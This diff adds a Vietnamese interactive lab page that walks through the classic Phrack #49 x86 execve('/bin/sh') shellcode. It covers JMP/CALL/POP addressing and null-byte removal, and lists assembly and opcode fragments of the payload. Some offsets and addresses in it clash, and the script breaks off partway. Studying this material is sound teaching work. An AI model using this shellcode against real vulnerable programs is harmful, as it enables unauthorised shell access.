@@ -1,0 +1,1169 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lab: Shellcode JMP / CALL / POP & Loại bỏ Byte 0x00</title>
+  <style>
+:root {
+  --bg: #F4EFE6;
+  --surface: #FAF6EF;
+  --surface-alt: #EFE8DA;
+  --text: #26211B;
+  --muted: #574D40;
+  --accent: #9A4D2A;
+  --accent-soft: rgba(154, 77, 42, 0.13);
+  --border: #C6B9A1;
+  --code-bg: #211C17;
+  --code-text: #F4EFE6;
+  --ok: #2D6A4F;
+  --ok-bg: rgba(45, 106, 79, 0.14);
+  --warn: #B45309;
+  --warn-bg: rgba(180, 83, 9, 0.14);
+  --err: #B91C1C;
+  --err-bg: rgba(185, 28, 28, 0.14);
+  --info: #1D4ED8;
+  --info-bg: rgba(29, 78, 216, 0.11);
+  --font-sans: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+  --font-mono: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+}
+
+* { box-sizing: border-box; }
+
+html, body {
+  margin: 0;
+  padding: 0;
+  background: var(--bg);
+  color: var(--text);
+  font-family: var(--font-sans);
+  line-height: 1.5;
+  -webkit-text-size-adjust: 100%;
+}
+
+.lab-shell {
+  width: 100%;
+  max-width: 780px;
+  margin: 0 auto;
+  padding: 12px;
+}
+
+.lab-header {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 12px;
+  padding: 12px 14px;
+  margin-bottom: 10px;
+}
+
+.lab-kicker {
+  margin: 0 0 3px 0;
+  font-size: 11px;
+  font-weight: 700;
+  letter-spacing: 0.05em;
+  text-transform: uppercase;
+  color: var(--accent);
+}
+
+.lab-title {
+  margin: 0 0 4px 0;
+  font-size: 16px;
+  font-weight: 700;
+  color: var(--text);
+  line-height: 1.3;
+}
+
+.lab-subtitle {
+  margin: 0;
+  font-size: 13px;
+  color: var(--muted);
+}
+
+.mode-bar {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 8px;
+  margin-bottom: 10px;
+}
+
+.mode-btn {
+  flex: 1 1 160px;
+  min-height: 42px;
+  padding: 8px 12px;
+  border-radius: 9px;
+  border: 1px solid var(--border);
+  background: var(--surface);
+  color: var(--text);
+  font-family: var(--font-sans);
+  font-size: 12.5px;
+  font-weight: 600;
+  cursor: pointer;
+  transition: background 0.15s ease, border-color 0.15s ease, color 0.15s ease;
+  text-align: center;
+}
+
+.mode-btn:hover { border-color: var(--accent); }
+
+.mode-btn.active {
+  background: var(--accent);
+  border-color: var(--accent);
+  color: #FAF6EF;
+}
+
+.stage-card {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 12px;
+  padding: 10px;
+  margin-bottom: 10px;
+}
+
+.stage-meta {
+  display: flex;
+  flex-wrap: wrap;
+  align-items: center;
+  justify-content: space-between;
+  gap: 6px;
+  margin-bottom: 6px;
+}
+
+.badge {
+  display: inline-block;
+  padding: 3px 9px;
+  border-radius: 999px;
+  font-size: 11px;
+  font-weight: 700;
+  letter-spacing: 0.02em;
+  background: var(--accent-soft);
+  color: var(--accent);
+  border: 1px solid var(--border);
+}
+
+.badge.ok { background: var(--ok-bg); color: var(--ok); border-color: var(--ok); }
+.badge.warn { background: var(--warn-bg); color: var(--warn); border-color: var(--warn); }
+.badge.err { background: var(--err-bg); color: var(--err); border-color: var(--err); }
+
+.mode-note {
+  font-size: 12.5px;
+  color: var(--muted);
+  margin: 0 0 8px 0;
+}
+
+.svg-frame {
+  width: 100%;
+  background: var(--bg);
+  border: 1px solid var(--border);
+  border-radius: 9px;
+  padding: 4px;
+  overflow: hidden;
+}
+
+.svg-frame svg {
+  display: block;
+  width: 100%;
+  max-width: 100%;
+  height: auto;
+  font-family: var(--font-sans);
+}
+
+.controls {
+  display: flex;
+  flex-wrap: wrap;
+  align-items: center;
+  gap: 8px;
+  margin-bottom: 10px;
+}
+
+.ctrl-btn {
+  min-height: 42px;
+  padding: 8px 12px;
+  border-radius: 9px;
+  border: 1px solid var(--border);
+  background: var(--surface);
+  color: var(--text);
+  font-family: var(--font-sans);
+  font-size: 13px;
+  font-weight: 600;
+  cursor: pointer;
+}
+
+.ctrl-btn.primary {
+  background: var(--accent);
+  border-color: var(--accent);
+  color: #FAF6EF;
+}
+
+.ctrl-btn:disabled {
+  opacity: 0.45;
+  cursor: not-allowed;
+}
+
+.step-counter {
+  flex: 1 1 80px;
+  text-align: center;
+  font-size: 13px;
+  font-weight: 700;
+  color: var(--text);
+  font-variant-numeric: tabular-nums;
+}
+
+.explain-card {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-left: 4px solid var(--accent);
+  border-radius: 10px;
+  padding: 10px 12px;
+  margin-bottom: 10px;
+}
+
+.explain-title {
+  margin: 0 0 4px 0;
+  font-size: 14px;
+  font-weight: 700;
+  color: var(--text);
+}
+
+.explain-text {
+  margin: 0 0 8px 0;
+  font-size: 13px;
+  color: var(--text);
+}
+
+.asm-pill {
+  display: block;
+  width: 100%;
+  background: var(--code-bg);
+  color: var(--code-text);
+  font-family: var(--font-mono);
+  font-size: 11.5px;
+  padding: 7px 10px;
+  border-radius: 7px;
+  overflow-x: auto;
+  white-space: nowrap;
+}
+
+.table-card {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 12px;
+  overflow: hidden;
+}
+
+.table-wrap {
+  width: 100%;
+  overflow-x: auto;
+}
+
+table {
+  width: 100%;
+  border-collapse: collapse;
+  font-size: 12.5px;
+}
+
+th, td {
+  padding: 8px 10px;
+  border-bottom: 1px solid var(--border);
+  text-align: left;
+  vertical-align: top;
+}
+
+th {
+  background: var(--surface-alt);
+  color: var(--muted);
+  font-size: 11.5px;
+  font-weight: 700;
+  text-transform: uppercase;
+  letter-spacing: 0.03em;
+}
+
+tr:last-child td { border-bottom: none; }
+
+.mono {
+  font-family: var(--font-mono);
+  font-variant-numeric: tabular-nums;
+  word-break: break-word;
+}
+
+@media (max-width: 420px) {
+  .lab-shell { padding: 8px; }
+  .ctrl-btn { flex: 1 1 42%; font-size: 12.5px; }
+  .step-counter { flex: 1 1 100%; order: -1; }
+  th, td { padding: 7px 8px; font-size: 12px; }
+}
+  </style>
+</head>
+<body>
+  <main class="lab-shell">
+    <header class="lab-header">
+      <p class="lab-kicker">PHRACK #49 · CHƯƠNG 2 · POSITION-INDEPENDENT SHELLCODE</p>
+      <h1 class="lab-title" id="labTitle"></h1>
+      <p class="lab-subtitle" id="labSubtitle"></p>
+    </header>
+
+    <div class="mode-bar" id="modeBar" role="tablist" aria-label="Chế độ mô phỏng"></div>
+
+    <section class="stage-card">
+      <div class="stage-meta">
+        <span class="badge" id="modeBadge"></span>
+        <span class="badge" id="stepBadge"></span>
+      </div>
+      <p class="mode-note" id="modeNote"></p>
+      <div class="svg-frame">
+        <svg id="diagram" viewBox="0 0 480 356" role="img" aria-label="Sơ đồ minh họa trực quan"></svg>
+      </div>
+    </section>
+
+    <nav class="controls" aria-label="Điều khiển từng bước">
+      <button type="button" class="ctrl-btn" id="btnPrev">← Trước</button>
+      <span class="step-counter" id="stepCounter">Bước 1/5</span>
+      <button type="button" class="ctrl-btn primary" id="btnNext">Tiếp →</button>
+      <button type="button" class="ctrl-btn" id="btnReset">Đặt lại</button>
+    </nav>
+
+    <section class="explain-card" aria-live="polite">
+      <h2 class="explain-title" id="stepTitle"></h2>
+      <p class="explain-text" id="stepExplain"></p>
+      <code class="asm-pill" id="stepAsm"></code>
+    </section>
+
+    <section class="table-card">
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr><th>Thanh ghi / Ô nhớ</th><th>Giá trị</th><th>Vai trò & Ghi chú</th></tr>
+          </thead>
+          <tbody id="stateRows"></tbody>
+        </table>
+      </div>
+    </section>
+  </main>
+
+  <script>
+const LAB_DATA = /* @LAB_DATA_START */
+{
+  "title": "Shellcode Độc lập Vị trí: JMP / CALL / POP & Loại bỏ Byte 0x00",
+  "subtitle": "Theo dõi 45 byte mã máy x86 tự tìm chuỗi \"/bin/sh\" qua %esi, tự vá vùng nhớ Stack và kích hoạt int $0x80",
+  "modes": [
+    {
+      "id": "pic-nonull",
+      "label": "Chuẩn JMP/CALL/POP (0 byte 0x00)",
+      "note": "CALL lùi -0x24 sinh mã e8 dc ff ff ff; xorl + movb $0xb,%al giúp 45 byte hoàn toàn không chứa 0x00 nên vượt qua strcpy()."
+    },
+    {
+      "id": "naive-null",
+      "label": "Mã Ngây thơ (Chứa 0x00 bị strcpy Cắt)",
+      "note": "Nếu dùng movl $0x0, 0xc(%esi) (c7 46 0c 00 00 00 00) hoặc movl $0xb, %eax (b8 0b 00 00 00), strcpy() dừng ngay tại byte 0x00 đầu tiên!"
+    }
+  ],
+  "steps": [
+    {
+      "step": 1,
+      "title": "1. Nạp Payload bằng strcpy() & Lệnh JMP +0x1f",
+      "explanation": "Trong kịch bản chuẩn không có byte 0x00, strcpy() chép trọn vẹn 45 byte mã máy vào vùng đệm tại 0xbffff640 và lệnh JMP đầu tiên nhảy vọt 31 byte xuống CALL ở +0x21. Nếu dùng chỉ thị chứa byte 0x00, strcpy() đứt gánh ngay giữa chừng trước khi tới int $0x80.",
+      "byMode": {
+        "pic-nonull": {
+          "badge": "45/45 BYTE SẠCH (0 NULL)",
+          "badgeKind": "ok",
+          "eip": "0xbffff640",
+          "esp": "0xbffff630",
+          "esi": "chưa xác định",
+          "eax": "rác",
+          "asm": "0xbffff640: eb 1f -> jmp 0xbffff661 (CALL -0x24)",
+          "activeBlock": "jmp",
+          "stackTopVal": "<trống>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "2f 62 69 6e 2f 73 68",
+              "state": "raw"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "Ký tự kết thúc",
+              "val": "<byte đệm non-null>",
+              "state": "raw"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<chưa ghi>",
+              "state": "empty"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<chưa ghi>",
+              "state": "empty"
+            }
+          ],
+          "rows": [
+            [
+              "EIP",
+              "0xbffff640",
+              "Nhảy tương đối +0x1f tới 0xbffff661"
+            ],
+            [
+              "Tổng byte copy",
+              "45 / 45 byte",
+              "Không có byte 0x00 -> strcpy() chép đủ 100%"
+            ],
+            [
+              "CALL kế tiếp",
+              "0xbffff661 (e8 dc ff ff ff)",
+              "Độ lệch âm -0x24 tránh 3 byte 00 00 00"
+            ]
+          ]
+        },
+        "naive-null": {
+          "badge": "STRCPY DỪNG TẠI +0x09 (BYTE 0x00)!",
+          "badgeKind": "err",
+          "eip": "0xbffff640",
+          "esp": "0xbffff630",
+          "esi": "chưa xác định",
+          "eax": "rác",
+          "asm": "c6 46 07 [00] -> strcpy() coi 0x00 tại +0x09 là hết chuỗi và dừng!",
+          "activeBlock": "broken",
+          "stackTopVal": "<cụt chuỗi>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "<KHÔNG ĐƯỢC CHÉP>",
+              "state": "err"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "Ký tự kết thúc",
+              "val": "<KHÔNG ĐƯỢC CHÉP>",
+              "state": "err"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<rác ngăn xếp>",
+              "state": "err"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<rác ngăn xếp>",
+              "state": "err"
+            }
+          ],
+          "rows": [
+            [
+              "Lệnh chứa NULL",
+              "movb $0x0, 0x7(%esi)",
+              "Mã máy c6 46 07 00 (byte 0x00 tại offset +0x09)"
+            ],
+            [
+              "Tổng byte copy",
+              "9 / 45 byte",
+              "Dừng tại 0x00 đầu tiên — mất int $0x80 & \"/bin/sh\""
+            ],
+            [
+              "Hệ quả JMP +0x1f",
+              "Nhảy vào vùng rác",
+              "Chưa có CALL ở +0x21 trên Stack -> SIGILL/SIGSEGV"
+            ]
+          ]
+        }
+      }
+    },
+    {
+      "step": 2,
+      "title": "2. CALL -0x24 đẩy Địa chỉ \"/bin/sh\" lên Đỉnh Stack",
+      "explanation": "Phần cứng x86 thực thi CALL như thao tác đẩy địa chỉ byte kế tiếp (0xbffff666 — chính là đầu chuỗi \"/bin/sh\") xuống [ESP] làm địa chỉ trả về giả. Sau đó EIP nhảy ngược về 0xbffff642 nhờ offset âm -0x24 (0xffffffdc) không hề chứa byte 0x00.",
+      "byMode": {
+        "pic-nonull": {
+          "badge": "STACK[ESP] = 0xbffff666",
+          "badgeKind": "ok",
+          "eip": "0xbffff661",
+          "esp": "0xbffff62c",
+          "esi": "chờ POPL",
+          "eax": "rác",
+          "asm": "0xbffff661: call 0xbffff642 ; push 0xbffff666 -> [0xbffff62c]",
+          "activeBlock": "call",
+          "stackTopVal": "0xbffff666",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "2f 62 69 6e 2f 73 68",
+              "state": "raw"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "Ký tự kết thúc",
+              "val": "<byte đệm non-null>",
+              "state": "raw"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<chưa ghi>",
+              "state": "empty"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<chưa ghi>",
+              "state": "empty"
+            }
+          ],
+          "rows": [
+            [
+              "ESP mới",
+              "0xbffff62c",
+              "Giảm 4 byte khi CALL đẩy địa chỉ kế tiếp"
+            ],
+            [
+              "[ESP] trên Stack",
+              "0xbffff666",
+              "Địa chỉ thật trong RAM của chuỗi \"/bin/sh\"!"
+            ],
+            [
+              "EIP tiếp theo",
+              "0xbffff642",
+              "0xbffff666 + (-0x24) = 0xbffff642 (popl %esi)"
+            ]
+          ]
+        },
+        "naive-null": {
+          "badge": "CRASH: KHÔNG CÓ LỆNH CALL",
+          "badgeKind": "err",
+          "eip": "0xbffff661",
+          "esp": "0xbffff630",
+          "esi": "chưa xác định",
+          "eax": "rác",
+          "asm": "0xbffff661: <dữ liệu rác chưa được copy do strcpy cắt tại +0x0b>",
+          "activeBlock": "broken",
+          "stackTopVal": "<không có>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "<MẤT DỮ LIỆU>",
+              "state": "err"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "Ký tự kết thúc",
+              "val": "<MẤT DỮ LIỆU>",
+              "state": "err"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<rác ngăn xếp>",
+              "state": "err"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<rác ngăn xếp>",
+              "state": "err"
+            }
+          ],
+          "rows": [
+            [
+              "Nguyên nhân",
+              "Byte 0x00 tại offset +0x09",
+              "Chuỗi payload bị cắt cụt trước vị trí CALL"
+            ],
+            [
+              "[ESP] trên Stack",
+              "<rác cũ>",
+              "Không đẩy được địa chỉ chuỗi"
+            ],
+            [
+              "Trạng thái CPU",
+              "SIGSEGV / SIGILL",
+              "Khác hẳn khi dùng lệnh xorl %eax,%eax"
+            ]
+          ]
+        }
+      }
+    },
+    {
+      "step": 3,
+      "title": "3. POPL %esi & Tự vá Chuỗi + Mảng name[] trên Stack",
+      "explanation": "Lệnh popl %esi rút 0xbffff666 từ đỉnh Stack làm mốc động, giúp mã chạy đúng ở bất kỳ địa chỉ nào. Tiếp đó xorl %eax, %eax đưa EAX về 0 để tự ghi byte '\\0' vào [ESI+7], ghi con trỏ ESI vào name[0] ([ESI+8]) và NULL vào name[1] ([ESI+12]).",
+      "byMode": {
+        "pic-nonull": {
+          "badge": "TỰ VÁ VÙNG NHỚ W+X",
+          "badgeKind": "ok",
+          "eip": "0xbffff64e",
+          "esp": "0xbffff630",
+          "esi": "0xbffff666",
+          "eax": "0x00000000",
+          "asm": "popl %esi; movl %esi,8(%esi); xorl %eax,%eax; movb %al,7(%esi); movl %eax,12(%esi)",
+          "activeBlock": "patch",
+          "stackTopVal": "<đã pop vào ESI>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "2f 62 69 6e 2f 73 68",
+              "state": "ok"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "NUL ('\\0')",
+              "val": "0x00 @ 0xbffff66d",
+              "state": "ok"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "0xbffff666 (66 f6 ff bf)",
+              "state": "ok"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "0x00000000 (NULL)",
+              "state": "ok"
+            }
+          ],
+          "rows": [
+            [
+              "ESI",
+              "0xbffff666",
+              "Địa chỉ gốc động của \"/bin/sh\\0\""
+            ],
+            [
+              "[ESI + 7]",
+              "0x00 (1 byte AL)",
+              "Tự vá ký tự kết thúc tại 0xbffff66d"
+            ],
+            [
+              "[ESI + 8] (name[0])",
+              "0xbffff666",
+              "Con trỏ trỏ về \"/bin/sh\" tại 0xbffff66e"
+            ],
+            [
+              "[ESI + 12] (name[1])",
+              "0x00000000",
+              "Từ NULL kết thúc mảng argv tại 0xbffff672"
+            ]
+          ]
+        },
+        "naive-null": {
+          "badge": "ĐỊA CHỈ CỨNG HOẶC BỊ CẮT",
+          "badgeKind": "err",
+          "eip": "0xbffff646",
+          "esp": "0xbffff630",
+          "esi": "không hợp lệ",
+          "eax": "rác",
+          "asm": "movl $0x80027b8, ... / movl $0x0, 0xc(%esi) -> 0x00 cắt chuỗi",
+          "activeBlock": "broken",
+          "stackTopVal": "<lỗi>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "<thiếu>",
+              "state": "err"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "NUL ('\\0')",
+              "val": "<thiếu>",
+              "state": "err"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<thiếu>",
+              "state": "err"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<thiếu>",
+              "state": "err"
+            }
+          ],
+          "rows": [
+            [
+              "Lỗi tự vá",
+              "Không thực thi được",
+              "Payload thiếu toàn bộ phần sau byte 0x00"
+            ],
+            [
+              "Cơ chế 1996 W+X",
+              "Vùng Stack có W & X",
+              "Mã chuẩn tự sửa đổi hợp pháp trên Stack 1996"
+            ]
+          ]
+        }
+      }
+    },
+    {
+      "step": 4,
+      "title": "4. Nạp Thanh ghi ABI Linux x86 & Kích hoạt int $0x80",
+      "explanation": "Lệnh movb $0xb, %al đặt số hiệu syscall 11 (sys_execve) mà không làm bẩn 24 bit cao đã được xóa 0 trước đó. Ba thanh ghi EBX, ECX, EDX lần lượt nhận địa chỉ \"/bin/sh\", &name[0] và &name[1] trước khi ngắt mềm int $0x80 chuyển vào kernel.",
+      "byMode": {
+        "pic-nonull": {
+          "badge": "INT 0x80 -> SYS_EXECVE (11)",
+          "badgeKind": "ok",
+          "eip": "0xbffff658",
+          "esp": "0xbffff630",
+          "esi": "0xbffff666",
+          "eax": "0x0000000b",
+          "asm": "movb $0xb,%al; movl %esi,%ebx; leal 8(%esi),%ecx; leal 12(%esi),%edx; int $0x80",
+          "activeBlock": "syscall",
+          "stackTopVal": "<sạch>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "2f 62 69 6e 2f 73 68",
+              "state": "ok"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "NUL ('\\0')",
+              "val": "0x00 @ 0xbffff66d",
+              "state": "ok"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "0xbffff666",
+              "state": "ok"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "0x00000000",
+              "state": "ok"
+            }
+          ],
+          "rows": [
+            [
+              "EAX (syscall #)",
+              "0x0000000b (11)",
+              "b0 0b (không dùng b8 0b 00 00 00!)"
+            ],
+            [
+              "EBX (arg1: filename)",
+              "0xbffff666",
+              "Trỏ tới \"/bin/sh\\0\""
+            ],
+            [
+              "ECX (arg2: argv)",
+              "0xbffff66e",
+              "Trỏ tới mảng [\"/bin/sh\", NULL]"
+            ],
+            [
+              "EDX (arg3: envp)",
+              "0xbffff672",
+              "Trỏ tới con trỏ NULL (tương đương char* envp[]={NULL})"
+            ]
+          ]
+        },
+        "naive-null": {
+          "badge": "KHÔNG TỚI ĐƯỢC INT 0x80",
+          "badgeKind": "err",
+          "eip": "0xbffff658",
+          "esp": "0xbffff630",
+          "esi": "không hợp lệ",
+          "eax": "0x00000000 (chưa nạp)",
+          "asm": "movl $0xb, %eax = b8 0b [00] 00 00 -> bị strcpy cắt từ trước!",
+          "activeBlock": "broken",
+          "stackTopVal": "<lỗi>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "<rỗng>",
+              "state": "err"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "NUL ('\\0')",
+              "val": "<rỗng>",
+              "state": "err"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<rỗng>",
+              "state": "err"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<rỗng>",
+              "state": "err"
+            }
+          ],
+          "rows": [
+            [
+              "movl $0xb, %eax",
+              "b8 0b 00 00 00",
+              "Chứa tới 3 byte 0x00 nên hỏng khi đưa qua strcpy"
+            ],
+            [
+              "Giải pháp chuẩn",
+              "xorl %eax,%eax + movb $0xb,%al",
+              "Tổng 4 byte (31 c0 b0 0b), 0 byte 0x00"
+            ]
+          ]
+        }
+      }
+    },
+    {
+      "step": 5,
+      "title": "5. Nhân Thực thi /bin/sh (Hoặc Dự phòng sys_exit)",
+      "explanation": "Nhân Linux nạp hình ảnh /bin/sh thay thế tiến trình hiện tại, mở ra shell tương tác với quyền của tiến trình bị khai thác. Nếu execve() trả về lỗi, 4 lệnh dự phòng cuối đặt EBX = 0, EAX = 1 và gọi int $0x80 (sys_exit) để thoát sạch.",
+      "byMode": {
+        "pic-nonull": {
+          "badge": "MỞ SHELL /bin/sh THÀNH CÔNG",
+          "badgeKind": "ok",
+          "eip": "Kernel -> /bin/sh",
+          "esp": "0xbffff630",
+          "esi": "0xbffff666",
+          "eax": "0x0000000b -> /bin/sh",
+          "asm": "execve(\"/bin/sh\", [\"/bin/sh\", NULL], [NULL]) ; dự phòng: sys_exit(0)",
+          "activeBlock": "done",
+          "stackTopVal": "<hoàn tất>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "Đã nạp vào kernel",
+              "state": "ok"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "NUL ('\\0')",
+              "val": "0x00 hợp lệ",
+              "state": "ok"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "0xbffff666",
+              "state": "ok"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "0x00000000",
+              "state": "ok"
+            }
+          ],
+          "rows": [
+            [
+              "Kết quả execve()",
+              "Chạy /bin/sh",
+              "Tiến trình biến thành shell (kế thừa UID/EUID)"
+            ],
+            [
+              "Nhánh dự phòng",
+              "xorl %ebx,%ebx; movl %ebx,%eax; incl %eax; int $0x80",
+              "EAX=1 (sys_exit), EBX=0, hoàn toàn không có 0x00"
+            ],
+            [
+              "Lưu ý 2026 (NX/W^X)",
+              "Bị chặn bởi NX bit",
+              "Ngày nay Stack không có quyền X nên kỹ thuật tự vá bị SIGSEGV"
+            ]
+          ]
+        },
+        "naive-null": {
+          "badge": "THẤT BẠI (SIGSEGV / SIGILL)",
+          "badgeKind": "err",
+          "eip": "Lỗi thực thi",
+          "esp": "0xbffff630",
+          "esi": "không hợp lệ",
+          "eax": "không hợp lệ",
+          "asm": "Tiến trình chết vì nhảy vào phần Stack chưa được chép đầy đủ",
+          "activeBlock": "broken",
+          "stackTopVal": "<crash>",
+          "memSlots": [
+            {
+              "off": "+0x00..+0x06",
+              "label": "\"/bin/sh\"",
+              "val": "<bị cắt>",
+              "state": "err"
+            },
+            {
+              "off": "+0x07 (1B)",
+              "label": "NUL ('\\0')",
+              "val": "<bị cắt>",
+              "state": "err"
+            },
+            {
+              "off": "+0x08..+0x0b",
+              "label": "name[0]",
+              "val": "<bị cắt>",
+              "state": "err"
+            },
+            {
+              "off": "+0x0c..+0x0f",
+              "label": "name[1]",
+              "val": "<bị cắt>",
+              "state": "err"
+            }
+          ],
+          "rows": [
+            [
+              "Kết quả cuối",
+              "SIGSEGV / SIGILL",
+              "Không có syscall nào được thực thi"
+            ],
+            [
+              "Bài học cốt lõi",
+              "Mọi byte payload != 0x00",
+              "Loại bỏ hoàn toàn 0x00 là điều kiện tiên quyết với hàm chuỗi C"
+            ]
+          ]
+        }
+      }
+    }
+  ]
+}
+/* @LAB_DATA_END */;
+
+function renderLabSpecific(mode, baseStep, st) {
+  const svg = document.getElementById("diagram");
+  const isErr = st.badgeKind === "err";
+  const statusColor = isErr ? "var(--err)" : "var(--ok)";
+  const ab = st.activeBlock || "";
+
+  let out = "";
+  out += `<rect x="8" y="8" width="464" height="32" rx="7" fill="var(--surface)" stroke="var(--border)"/>`;
+  out += `<text x="18" y="28" font-size="11" font-weight="700" fill="var(--text)">MÃ ĐỘC LẬP VỊ TRÍ (45 BYTE)</text>`;
+  out += `<text x="462" y="28" font-size="11" font-weight="700" font-family="var(--font-mono)" text-anchor="end" fill="${statusColor}">EIP = ${escHtml(st.eip)}</text>`;
+
+  const blocks = [
+    { id: "jmp",     off: "+0x00 (2B)",  hx: "eb 1f",          lbl: "jmp +0x1f -> +0x21" },
+    { id: "patch",   off: "+0x02 (22B)", hx: isErr ? "5e ... c6 46 07 [00]" : "5e 89 76 08 31 c0 ...", lbl: isErr ? "CHỨA 0x00 -> CẮT!" : "popl %esi & tự vá \0, name[]" },
+    { id: "syscall", off: "+0x18 (11B)", hx: "b0 0b ... cd 80", lbl: "AL=0xb, EBX/ECX/EDX, int 0x80" },
+    { id: "call",    off: "+0x21 (5B)",  hx: "e8 dc ff ff ff", lbl: "call -0x24 (đẩy 0xbffff666)" },
+    { id: "str",     off: "+0x26 (7B)",  hx: "2f 62 69 6e 2f 73 68", lbl: 'Chuỗi "/bin/sh" ngay sau CALL' }
+  ];
+
+  const startY = 50;
+  const bh = 52;
+  const gap = 8;
+
+  blocks.forEach((b, idx) => {
+    const y = startY + idx * (bh + gap);
+    const deadInNaive = isErr && idx >= 2;
+    const isHit = (ab === b.id) || (ab === "broken" && idx === 1) || (ab === "done" && idx === 2);
+
+    let fill = "var(--surface)";
+    let stroke = "var(--border)";
+    let dash = "";
+    let sw = 1.1;
+
+    if (deadInNaive) {
+      fill = "var(--surface-alt)";
+      stroke = "var(--err)";
+      dash = "4 3";
+    } else if (isHit) {
+      fill = isErr ? "var(--err-bg)" : "var(--ok-bg)";
+      stroke = isErr ? "var(--err)" : "var(--ok)";
+      sw = 2.1;
+    } else if (ab === "call" && idx === 4) {
+      fill = "var(--warn-bg)";
+      stroke = "var(--warn)";
+      sw = 1.8;
+    }
+
+    out += `<rect x="44" y="${y}" width="204" height="${bh}" rx="7" fill="${fill}" stroke="${stroke}" stroke-width="${sw}" ${dash ? `stroke-dasharray="${dash}"` : ""}/>`;
+    out += `<text x="52" y="${y + 15}" font-size="9.5" font-weight="700" font-family="var(--font-mono)" fill="${isHit ? stroke : "var(--muted)"}">${b.off}</text>`;
+    out += `<text x="240" y="${y + 15}" font-size="9" font-family="var(--font-mono)" text-anchor="end" fill="${isErr && idx === 1 ? "var(--err)" : "var(--muted)"}">${escHtml(b.hx)}</text>`;
+    out += `<text x="52" y="${y + 37}" font-size="10.8" font-weight="700" fill="${deadInNaive ? "var(--muted)" : "var(--text)"}">${deadInNaive ? "<không được strcpy chép>" : escHtml(b.lbl)}</text>`;
+  });
+
+  // Left lane: JMP +0x1f -> CALL (+0x21)
+  if (!isErr) {
+    const yJmp = startY + 26;
+    const yCall = startY + 3 * (bh + gap) + 26;
+    const jmpActive = ab === "jmp";
+    const jmpCol = jmpActive ? "var(--ok)" : "var(--muted)";
+    out += `<path d="M 44 ${yJmp} L 18 ${yJmp} L 18 ${yCall} L 40 ${yCall}" fill="none" stroke="${jmpCol}" stroke-width="${jmpActive ? 2.4 : 1.3}"/>`;
+    out += `<polygon points="40,${yCall - 4} 46,${yCall} 40,${yCall + 4}" fill="${jmpCol}"/>`;
+    out += `<text x="14" y="${(yJmp + yCall) / 2}" font-size="9" font-weight="700" fill="${jmpCol}" transform="rotate(-90 14 ${(yJmp + yCall) / 2})" text-anchor="middle">JMP +0x1f</text>`;
+
+    // Right lane of code column: CALL -0x24 -> POPL %esi (+0x02)
+    const yPop = startY + 1 * (bh + gap) + 26;
+    const callActive = ab === "call";
+    const callCol = callActive ? "var(--accent)" : "var(--muted)";
+    out += `<path d="M 248 ${yCall} L 274 ${yCall} L 274 ${yPop} L 252 ${yPop}" fill="none" stroke="${callCol}" stroke-width="${callActive ? 2.4 : 1.3}"/>`;
+    out += `<polygon points="252,${yPop - 4} 246,${yPop} 252,${yPop + 4}" fill="${callCol}"/>`;
